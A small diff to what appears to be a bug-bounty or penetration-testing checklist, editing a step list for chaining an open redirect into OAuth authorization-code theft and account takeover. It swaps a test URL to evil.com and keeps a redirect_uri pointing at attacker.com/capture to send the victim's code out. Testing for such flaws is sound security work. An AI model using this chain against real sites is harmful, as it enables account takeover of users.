@@ -62,7 +62,7 @@ If you found A, immediately check these B candidates:
 
 ### Chain 2: Open Redirect → OAuth Code Theft → ATO
 ```
-1. Confirm open redirect: /redirect?to=https://example.com
+1. Confirm open redirect: /redirect?to=https://evil.com
 2. Find OAuth flow that uses redirect_uri
 3. Set redirect_uri = /redirect?to=https://attacker.com/capture
 4. Victim authorizes → code sent to attacker.com
